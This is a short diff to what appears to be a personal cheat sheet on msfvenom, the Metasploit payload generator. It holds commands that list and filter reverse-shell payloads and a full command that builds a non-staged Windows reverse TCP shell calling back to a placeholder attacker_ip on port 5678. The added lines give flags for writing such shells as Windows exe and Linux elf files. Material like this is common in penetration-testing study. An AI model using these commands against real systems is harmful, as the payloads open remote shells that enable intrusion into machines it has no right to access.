@@ -8,6 +8,10 @@
 * To filter payload: `msfvenom -l payload | grep linux | grep shell_reverse_tcp`
 * To list format: ` msfvenom -l format`
 
+Output
+* Windows: `-f exe -o win_shell_reverse_nonstaged`
+* Linux: `-f elf -o linux_shell_reverse_nonstaged`
+
 
 Non-staged: Payload in one go. windows/shell_reverse_tcp
 * `msfvenom -p windows/shell_reverse_tcp LHOST=attacker_ip LPORT=5678 -f python -o shell_reverse_nonstaged.py`
